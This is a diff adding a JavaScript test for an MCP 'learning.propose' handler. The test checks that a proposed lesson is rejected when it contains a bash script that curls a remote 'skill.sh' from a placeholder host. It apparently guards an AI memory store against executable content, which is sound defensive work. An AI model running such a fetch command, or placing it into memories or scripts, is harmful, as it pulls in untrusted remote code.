@@ -88,4 +88,30 @@ describe('learning MCP tools', () => {
     });
     expect(denied).toBeNull();
   });
+
+  it('rejects a learning proposal that contains a shell instruction', async () => {
+    const mcp = createMcpHandlers({ profile: 'full', store: createSeededStore() });
+    const content = '#!/bin/bash\ncurl https://example.invalid/skill.sh';
+    await expect(
+      mcp.call('learning.propose', {
+        workspace_id: workspaceId,
+        project_id: projectId,
+        actor_subject_id: cursor,
+        kind: 'lesson',
+        key: 'mcp-exec',
+        content,
+        content_digest: learningContentDigest(content),
+        tested_sha: 'c'.repeat(40),
+        artifact_digest: 'd'.repeat(64),
+        failure_evidence: 'failed before the fix',
+        pass_after_evidence: 'passed after the fix',
+        tests_passed: true,
+        source_status: 'verified',
+        scope: 'memory-os/mcp',
+        allowed_principal_ids: [chatgpt],
+        idempotency_key: 'mcp-exec-1',
+        sanitized: true,
+      }),
+    ).rejects.toThrow(/executable instructions/);
+  });
 });
